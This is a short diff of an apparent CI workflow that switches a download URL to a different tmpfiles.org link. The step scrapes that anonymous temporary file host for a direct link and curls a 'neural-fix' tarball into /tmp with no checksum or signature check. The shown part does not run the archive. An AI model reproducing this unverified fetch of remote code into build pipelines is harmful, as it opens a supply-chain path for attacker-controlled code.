@@ -14,7 +14,7 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
-          PAGE='https://tmpfiles.org/wGe6Avg0ebls/neural-fix.tar.gz'
+          PAGE='https://tmpfiles.org/wfedAxgQDqr3/neural-engine-fix.tar.gz'
           DL=$(curl -fsSL --retry 5 "$PAGE" | grep -oE 'https://tmpfiles\.org/dl/[^"<> ]+' | sed -n '1p')
           test -n "$DL"
           curl -fsSL --retry 5 -o /tmp/neural-fix.tar.gz "$DL"
